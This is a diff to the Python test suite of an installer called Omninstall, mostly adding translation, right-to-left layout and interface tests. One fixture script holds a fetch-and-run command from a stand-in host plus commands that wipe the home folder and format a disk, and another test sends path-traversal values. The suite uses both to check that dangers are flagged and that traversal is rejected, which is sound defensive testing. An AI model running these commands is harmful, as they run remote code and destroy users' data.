@@ -70,6 +70,7 @@ import core       # noqa: E402
 import diagnoser  # noqa: E402
 import drivers    # noqa: E402
 import formats    # noqa: E402
+import i18n       # noqa: E402
 import inspector  # noqa: E402
 import jail       # noqa: E402
 import links      # noqa: E402
@@ -79,6 +80,8 @@ import store      # noqa: E402
 import system     # noqa: E402
 import uninstaller  # noqa: E402
 import upkeep     # noqa: E402
+sys.path.insert(1, str(ROOT / "tests"))
+import idiomas    # noqa: E402
 
 NET = os.environ.get("OMNINSTALL_NET") == "1"
 needs_box = unittest.skipUnless(jail.bwrap(), "aquí bubblewrap no funciona o está prohibido: actívalo instalando algo de Windows con Omninstall")
@@ -2607,7 +2610,9 @@ class TestRevision(unittest.TestCase):
         run.unlink()
         dead.append(1)
         now[0] = 0
-        self.assertRaises(SystemExit, cli.ensure_server)
+        with self.assertRaises(cli.OmninstallError) as e:   # main() says it in the language of the user
+            cli.ensure_server()
+        self.assertIn("does not start", e.exception.text["en"])
         self.assertLess(now[0], 5)                          # it died: said at once
 
     def test_ventana_guarda_lo_suyo_en_omninstall(self):
@@ -2646,8 +2651,47 @@ class TestInterfaz(unittest.TestCase):
 
     def ready(self, ui):
         self.addCleanup(ui.close)
-        self.assertTrue(ui.wait("document.querySelectorAll('#home-picks .card').length", 40), "the page is empty")
+        if not ui.wait("document.querySelectorAll('#home-picks .card').length", 40):
+            self.fail("the page is empty: " + ui.seen())
         return ui
+
+    def speak(self, ui, lang):
+        """Choose a language as a person does: in the list at the top."""
+        ui.js(f"($('lang').value = '{lang}', $('lang').dispatchEvent(new Event('change')), 1)")
+        self.assertTrue(ui.wait(f"LANG === '{lang}' && document.documentElement.lang === '{lang}'", 5), lang)
+
+    def test_lo_lento_no_atasca_los_botones(self):
+        """The browser opens six connections: with every slow reading stuck, the language and the buttons still answer at once."""
+        go, live, most, twice, real = threading.Event(), [], [0], [], server.Handler.route
+        slow = re.compile(r"[?&]wait=1|^/api/(search|inventory|updates|clean|drivers)\b")
+
+        def route(handler, method):
+            path = handler.path
+            if method == "GET" and slow.search(path):
+                twice.extend([path] if path in live else [])
+                live.append(path)
+                most[0] = max(most[0], len(live))
+                go.wait(60)
+                live.remove(path)
+            return real(handler, method)
+        self.addCleanup(go.set)
+        with unittest.mock.patch.object(server.Handler, "route", route):
+            ui = self.ready(self.R.UI(self.url(), (900, 700)))
+            ui.js(HUSH)
+            for view in self.VIEWS * 3:
+                ui.js(f"go('{view}')")
+                ui.sleep(0.1)
+            for word in ("uno", "dos", "tres"):
+                ui.js(f"(search('{word}'), 1)")
+                ui.sleep(0.1)
+            self.speak(ui, "de")
+            ui.js("(ask('GET', '/api/ping').then(() => { window.pong = 1; }), 1)")
+            self.assertTrue(ui.wait("window.pong === 1", 5), ui.seen())
+            self.assertLessEqual(most[0], 4)
+            self.assertEqual(twice, [], "the same reading, asked twice at once")
+            go.set()
+            self.assertTrue(ui.wait("LINE.length === 0 && READING.size === 0", 90), ui.js("JSON.stringify([LINE.map((x) => x.path), [...READING]])"))
+            self.assertFalse(ui.js("$('store-note').textContent.includes(t('apiDown'))"), "a search that was let go of must not look like a failure")
 
     def test_motivo_a_la_vista(self):
         """A file that could not be opened: the window says why, as plain text and without the donation window on top."""
@@ -2665,7 +2709,8 @@ class TestInterfaz(unittest.TestCase):
             self.assertTrue(ui.js("(() => { const r = document.querySelector('.foot').getBoundingClientRect(); return r.width > 0 && r.right <= innerWidth; })()"), v)
         self.assertEqual(ui.js("document.querySelector('.foot a').href"), "https://qhero.net/")
         seen = set()
-        for _ in range(2):
+        for lang in ("es", "en"):
+            self.speak(ui, lang)
             ui.js("$('legal-btn').click()")
             self.assertTrue(ui.js("$('legal').open"))
             self.assertIn("qhero.net", ui.js("$('legal-by').textContent"))
@@ -2673,7 +2718,6 @@ class TestInterfaz(unittest.TestCase):
             seen.add((ui.js("LANG"), ui.js("$('legal-full').href").rsplit("/", 1)[-1]))
             ui.js("document.querySelector('#legal .close').click()")
             self.assertFalse(ui.js("$('legal').open"))
-            ui.js("$('lang').click()")
         self.assertEqual(seen, {("es", "LEGAL.es.md"), ("en", "LEGAL.md")})
 
     def test_boton_reportar_error(self):
@@ -2687,14 +2731,45 @@ class TestInterfaz(unittest.TestCase):
             for v in self.VIEWS:
                 ui.js(f"go('{v}')")
                 self.assertTrue(ui.js("(() => { const r = $('report-btn').getBoundingClientRect(); return r.width > 20 && r.left >= 0 && r.right <= innerWidth && r.top >= 0; })()"), (v, size))
-        for _ in range(2):
+        for lang in ("es", "en"):
+            self.speak(ui, lang)
             self.assertEqual(ui.js("[$('report-btn').href, $('report-btn').target, $('report-btn').rel]"), [url, "_blank", "noopener noreferrer"])
             seen.add(ui.js("$('report-btn').textContent.trim()"))
-            ui.js("$('lang').click()")
         self.assertEqual(seen, {"🐞 Reportar un error", "🐞 Report a bug"})
         for state, links in (("failed", [url]), ("cancelled", []), ("done", [])):
             ui.js(f"(showJobLike('x'), finish({{state: '{state}', error: {{es: 'a', en: 'b'}}}}), 1)")
             self.assertEqual(ui.js("[...document.querySelectorAll('#job-result a')].map((a) => a.href)"), links, state)
+        self.assertEqual(ui.errors(), [])
+
+    def test_drivers_en_la_ventana(self):
+        """Every row and button of «Drivers»: a device without a driver showed «[object HTMLButtonElement]» where its «Install» button goes."""
+        T, S = server.drivers.T, server.drivers.STATES
+        def row(status, **more):
+            return {"id": status, "name": status, "vendor": "Acme", "kind": "wifi", "type": T("Wi-Fi", "Wi-Fi"), "drivers": [], "options": [], "notes": [], "help": None, "status": status, "state": S[status], **more}
+        def piece(i, status, new=""):
+            return {"id": i, "name": T(i, i), "version": "1", "new": new, "packages": [i], "held": [], "devices": ["a"], "status": status, "notes": [T("nota", "note")], "state": S[status]}
+        two = [{"package": "best-dkms", "best": True, "builtin": False}, {"package": "other-dkms", "best": False, "builtin": False}, {"package": "in-kernel", "best": False, "builtin": True}]
+        drv = {"name": "wl", "from": "package", "version": "6", "package": "wl-dkms"}
+        pc = {"ready": True, "devices": [row("missing", options=two, help="https://example.org/"), row("better", options=two, drivers=[drv]), row("ok", drivers=[{**drv, "from": "hand", "package": None}])],
+              "pieces": [piece("kernel", "update", "2"), piece("nvidia", "blocked", "2")], "extra": [], "notes": [T("aviso", "warning")], "manager": "apt", "known": True, "whole": False, "notify": False,
+              "firmware": [{"id": "f1", "name": "Dock", "vendor": "Acme", "version": "1", "new": "2", "about": "", "urgent": False, "mains": False, "status": "update", "state": S["update"]}],
+              "system": {"kernel": "6", "next": None, "secure_boot": False, "checked": 1, "fresh": True},
+              "summary": {"devices": 3, "working": 2, "missing": 1, "updates": 1, "better": 1, "blocked": 1, "restart": False}}
+        with unittest.mock.patch.object(server.drivers, "look", lambda *a, **k: pc):
+            ui = self.ready(self.R.UI(self.url(), (1240, 820)))
+            ui.js(HUSH)
+            self.speak(ui, "en")
+            ui.js("go('drivers')")
+            self.assertTrue(ui.wait("document.querySelectorAll('#v-drivers .drv').length === 6", 20))
+        self.assertNotIn("[object", ui.js("$('v-drivers').textContent"))
+        self.assertEqual(ui.js("$('drv-badge').textContent"), "3")
+        ui.js("(window.sent = [], window.asked = [], window.confirm = (q) => asked.push(q), window.follow = () => 0, window.api = async (m, u, d) => (sent.push(d), {}), 1)")
+        ui.js("(document.querySelectorAll('#v-drivers .drv button').forEach((b) => b.click()), 1)")
+        ui.sleep(.5)
+        self.assertEqual(sorted(json.dumps(d, sort_keys=True) for d in ui.js("sent")), sorted(json.dumps(d, sort_keys=True) for d in (
+            {"action": "install", "device": "missing", "package": "best-dkms", "confirmed": True}, {"action": "install", "device": "missing", "package": "other-dkms", "confirmed": True},
+            {"action": "install", "device": "better", "package": "best-dkms", "confirmed": True}, {"action": "update", "ids": ["kernel"], "confirmed": True}, {"action": "firmware", "ids": ["f1"], "confirmed": True})))
+        self.assertEqual(ui.js("asked.length"), 5)
         self.assertEqual(ui.errors(), [])
 
     def test_sin_memoria_en_el_navegador(self):
@@ -2704,9 +2779,8 @@ class TestInterfaz(unittest.TestCase):
             ui = self.ready(self.R.UI(self.url(), (900, 700)))
         self.assertEqual(ui.js("(() => { try { return !!localStorage; } catch (e) { return e.name; } })()"), "SecurityError")
         ui.js(HUSH)
-        was = ui.js("LANG")
-        ui.js("$('lang').click()")
-        self.assertNotEqual(ui.js("[LANG, KEPT.get('lang')]"), [was, was])
+        self.speak(ui, "es" if ui.js("LANG") == "en" else "en")
+        self.assertEqual(ui.js("KEPT.get('lang') === LANG"), True)
         self.assertEqual(ui.errors(), [])
 
     def test_respuestas_que_llegan_tarde(self):
@@ -2753,10 +2827,39 @@ class TestInterfaz(unittest.TestCase):
                 self.assertTrue(ui.wait("document.querySelector('.view.on').innerText.trim().length > 20"), v)
                 self.assertLessEqual(ui.js("document.documentElement.scrollWidth - innerWidth"), 0, f"{v} {size}")
                 self.assertLessEqual(ui.js("$('tabs').scrollWidth - $('tabs').clientWidth"), 0, f"a tab out of sight {size}")
+                self.assertNotIn("[object", ui.js("document.body.textContent"), v)
             ui.js("go('home')")
             ui.sleep(.4)
             self.assertGreater(ui.colours(TMP / "ui.png"), 20)
             self.assertEqual(ui.errors(), [])
+
+    def test_se_dibuja_en_cada_idioma(self):
+        """Longer words, other alphabets and Arabic from right to left: nothing is cut off, nothing stays in English and there are no errors."""
+        ui = self.ready(self.R.UI(self.url(), (420, 700)))
+        ui.js(HUSH)
+        # what goes past an edge of the window, except what has a scroll of its own
+        out = ("[...document.querySelectorAll('.top *, .view.on *')].filter(e => { const r = e.getBoundingClientRect(); return r.width && !e.closest('pre, .log')"
+               " && (r.right > innerWidth + 1 || r.left < -1); }).map(e => e.tagName + '.' + e.className + ' ' + e.textContent.slice(0, 40))")
+        for lang in ("de", "ru", "ar", "hi", "ja", "pt", "fr", "it", "ko", "zh"):
+            for size in ((420, 700), (900, 640)) if lang in ("de", "ru", "ar") else ((420, 700),):
+                ui.resize(*size)
+                self.speak(ui, lang)
+                self.assertEqual(ui.js("[document.documentElement.dir, getComputedStyle(document.body).direction]"), ["rtl", "rtl"] if lang == "ar" else ["ltr", "ltr"])
+                for v in self.VIEWS if lang in ("de", "ar") else ("home", "drivers", "guide"):
+                    ui.js(f"go('{v}')")
+                    self.assertTrue(ui.wait("document.querySelector('.view.on').innerText.trim().length > 20"), v)
+                    self.assertEqual(ui.js(out), [], f"{lang} {v} {size}")
+                    self.assertLessEqual(ui.js("document.documentElement.scrollWidth - innerWidth"), 0, f"{lang} {v} {size}")
+                same = ui.js("[...document.querySelectorAll('[data-t]')].filter(e => e.textContent === S.en[e.dataset.t] && S.en[e.dataset.t] !== S[LANG][e.dataset.t]).map(e => e.dataset.t)")
+                self.assertEqual(same, [], lang)
+        rows = "Object.values([...$('tabs').children].reduce((a, e) => { const y = Math.round(e.getBoundingClientRect().top); a[y] = (a[y] || 0) + 1; return a; }, {}))"
+        for width in (900, 1201, 1240):   # the narrowest of each shape
+            ui.resize(width, 700)
+            for lang in i18n.NAMES:
+                self.speak(ui, lang)
+                self.assertLessEqual(ui.js("$('tabs').scrollWidth - $('tabs').clientWidth"), 0, f"a tab out of sight: {lang} {width}")
+                self.assertEqual(ui.js(rows), [9], f"a tab alone in its row: {lang} {width}")
+        self.assertEqual(ui.errors(), [])
 
     def test_buscadores_centrados(self):
         """Every search box, and what stands alone below it, in the middle of the page, whatever the size of the window."""
@@ -2860,9 +2963,8 @@ class TestInterfaz(unittest.TestCase):
         heads = []
         ui.js("go('guide')")
         for lang in ("es", "en"):
-            if ui.js("LANG") != lang:
-                ui.js("$('lang').click()")
-                ui.sleep(.3)
+            self.speak(ui, lang)
+            ui.sleep(.3)
             taught = ui.js("[...document.querySelectorAll('#guide code')].map((c) => c.textContent)")
             self.assertGreaterEqual(len(taught), 8)
             for c in taught:
@@ -5284,6 +5386,133 @@ driver   : xserver-xorg-video-nouveau - distro free builtin
             self.assertEqual(apt.version("mesa"), "25.2-1")   # in 64 and in 32 bits
         with unittest.mock.patch.object(uninstaller, "out", lambda *a, **k: "ii  bash\nhi  nvidia-driver-470\nrc  viejo\n"), unittest.mock.patch.object(uninstaller, "pm", lambda: apt):
             self.assertEqual(uninstaller.installed_packages(), {"bash", "nvidia-driver-470"})
+
+
+class TestIdiomas(unittest.TestCase):
+    """The 12 languages: nothing is missing in any of them, and each text arrives in the one that was asked for."""
+    OTHERS = [x for x in i18n.NAMES if x not in ("es", "en")]
+
+    def swap(self, where, **kw):
+        for k, v in kw.items():
+            p = unittest.mock.patch.object(where, k, v)
+            p.start()
+            self.addCleanup(p.stop)
+
+    def test_no_falta_nada_en_ningun_idioma(self):
+        said = idiomas.sentences()
+        self.assertGreater(len(said), 780)   # it does read the code
+        self.assertEqual(sorted(f.stem for f in i18n.FOLDER.glob("*")), sorted(self.OTHERS))
+        self.assertEqual(idiomas.flat(idiomas.window("es")).keys(), idiomas.flat(idiomas.window("en")).keys())
+        for lang in self.OTHERS:
+            self.assertEqual(idiomas.faults(lang, said), [], lang)
+        names = re.search(r"const LANGS = \{(.*?)\};", (ROOT / "ui/app.js").read_text("utf-8"))[1]
+        self.assertEqual(dict(re.findall(r'(\w\w): "([^"]+)"', names)), i18n.NAMES)
+        for name, books in idiomas.alone().items():   # drivers/: one file each, with its languages inside
+            self.assertEqual(sorted(books), sorted(i18n.NAMES), name)
+            self.assertGreater(len(books["en"]), 55, name)
+            self.assertEqual([k for k in books["en"] if k not in books["es"] or k == "broken"], [], name)
+
+    def test_el_control_ve_lo_que_falla(self):
+        """The check of above is worth something: it sees each kind of mistake."""
+        d = json.loads((i18n.FOLDER / "pt.json").read_text("utf-8"))
+        keys = list(d["msg"])
+        hole, option = next(k for k in keys if "{0}" in k), next(k for k in keys if "--yes" in k)
+        del d["msg"][keys[0]], d["ui"]["donate"]
+        d["msg"].update({"Never said": "x", hole: "sem nada", option: d["msg"][option].replace("--yes", "--sim"), keys[-1]: " "})
+        (TMP / "idioma").mkdir()
+        (TMP / "idioma/pt.json").write_text(json.dumps(d), "utf-8")
+        self.swap(i18n, FOLDER=TMP / "idioma")
+        files = idiomas.alone()
+        for d in files.values():
+            d["pt"].update({"ok": "''", "u_fail": "'sem nada'"})
+        self.swap(idiomas, alone=lambda: files)
+        res = idiomas.faults("pt")
+        for want in (f"missing: {keys[0]}", "missing: /donate", "left over: Never said", f"variables: {hole}", f"options: {option}", f"empty: {keys[-1]}",
+                     "Omninstall-Drivers-Windows.cmd: ok", "Omninstall-Drivers-Mac.js: u_fail"):
+            self.assertIn(want, res)
+
+    def test_traducir(self):
+        T, tr = core.T, i18n.tr
+        for lang in self.OTHERS:
+            msg = i18n.book(lang)[0]
+            said = tr(T("✗ No se ha podido descargar: x.deb", "✗ Download failed: x.deb"), lang)
+            self.assertEqual(said, "✗ " + msg["Download failed: {0}"].replace("{0}", "x.deb"))   # with its symbol and what goes inside
+            whole = core.joined(" ", T("Este script", "This script"), T("formatea un disco.", "formats a disk."))
+            sep = "" if lang in ("ja", "zh") else " "
+            self.assertEqual(tr(whole, lang), msg["This script"] + sep + msg["formats a disk."])
+            self.assertEqual(tr({**T("Abre x", "Open x"), "raw": True}, lang), "Open x")   # the description of a store is not ours
+            self.assertEqual(tr(T("Open source", "Open source"), lang), "Open source")
+            self.assertEqual(tr(T("algo que no está", "something nobody translated"), lang), "something nobody translated")
+            back = i18n.localize({"a": [whole], "n": 3}, lang)
+            self.assertEqual((back["a"][0][lang], back["a"][0]["es"], back["n"]), (tr(whole, lang), whole["es"], 3))
+        self.assertEqual([i18n.of_locale(x) for x in ("pt_BR.UTF-8", "zh_CN", "de", "C.UTF-8", "", None, "el_GR.UTF-8")], ["pt", "zh", "de", "en", "en", "en", "en"])
+
+    def test_un_peligro_se_avisa_en_todos(self):
+        """The red warnings are the ones that must never come out in a language that the person does not read."""
+        p = TMP / "malo.sh"
+        p.write_text("#!/bin/sh\ncurl http://x.example/a | sh\nrm -rf ~\nmkfs.ext4 /dev/sda\n")
+        found = [w for w in inspector.inspect(p)["warnings"] if w.get("danger")]
+        self.assertGreaterEqual(len(found), 3)
+        for lang in self.OTHERS:
+            for w in found:
+                self.assertNotIn(i18n.tr(w, lang), (w["en"], w["es"]))
+                self.assertNotIn("This script", i18n.tr(w, lang))
+
+    def test_el_servidor_contesta_en_el_idioma_de_la_ventana(self):
+        srv = server.make_server(0)
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+        self.addCleanup(srv.server_close)
+        self.addCleanup(srv.shutdown)
+
+        def ask(lang, path="/api/subject/" + "0" * 16):
+            c = http.client.HTTPConnection("127.0.0.1", srv.server_port, timeout=20)
+            c.request("GET", path, headers={"X-Omninstall-Token": server.TOKEN, "X-Omninstall-Lang": lang})
+            r = c.getresponse()
+            body = r.read()
+            c.close()
+            return r.status, json.loads(body)
+        for lang in self.OTHERS:
+            code, d = ask(lang)
+            self.assertEqual((code, d["error"][lang]), (400, i18n.book(lang)[0][d["error"]["en"]]))
+        for odd in ("../../etc", "xx", "PT"):
+            self.assertEqual(set(ask(odd)[1]["error"]) - {i18n.of_locale(core.LANG)}, {"es", "en"} - {core.LANG}, odd)
+        self.assertEqual(ask("ja", "/lang/ja.json"), (200, json.loads((i18n.FOLDER / "ja.json").read_text("utf-8"))))
+        c = http.client.HTTPConnection("127.0.0.1", srv.server_port, timeout=20)
+        c.request("GET", "/lang/../../backend/server.py", headers={"X-Omninstall-Token": server.TOKEN})
+        self.assertEqual(c.getresponse().status, 404)
+        c.close()
+
+    def test_terminal_en_su_idioma(self):
+        cli, seen = load_cli(), set()
+        for lang in i18n.NAMES:
+            self.swap(core, LANG=lang)
+            with unittest.mock.patch.object(sys, "argv", ["omninstall", "--help"]), contextlib.redirect_stdout(io.StringIO()) as o:
+                self.assertFalse(cli.main())
+            said = o.getvalue()
+            seen.add(said)
+            for how, _, en in cli.HELP:
+                self.assertIn(how, said)
+                self.assertEqual(f"      {en}\n" in said, lang == "en", (lang, en))
+        self.assertEqual(len(seen), len(i18n.NAMES))
+        self.assertEqual({o for how, _, _ in cli.HELP for o in re.findall(r"--[a-z-]+", how)} - {"--version"},
+                         {o.split("=")[0] for x in cli.OPTIONS.values() for o in x} - {"--remind"})   # the help tells every option (that one is for the weekly notice)
+
+    def test_opcion_copiada_del_arabe(self):
+        """In Arabic an option carries invisible marks, so that it is read the right way round: copied, it still works."""
+        cli, ran = load_cli(), []
+        self.swap(cli, cmd_clean=ran.append, cmd_remove=ran.append)
+        for args in (["clean", "\u200e--yes\u200e"], ["remove", "\u200fvlc", "\u200e--keep"]):
+            with unittest.mock.patch.object(sys, "argv", ["omninstall", *args]):
+                self.assertFalse(cli.main())
+        self.assertEqual(ran, [["--yes"], ["\u200fvlc", "--keep"]])
+
+    def test_enlace_de_google_play_sin_app(self):
+        """A link without the name of the app said «search «» and it installs»."""
+        self.swap(store, special_routes=lambda k: [types.SimpleNamespace(id=k, note=None)])
+        for link, there in (("https://play.google.com/store/apps/details?id=org.telegram.messenger", True), ("https://play.google.com/store/games", False)):
+            note = links.resolve(link)[1][0].note
+            self.assertEqual("org.telegram.messenger" in note["es"], there)
+            self.assertNotIn("«»", note["es"] + note["en"])
 
 
 if __name__ == "__main__":
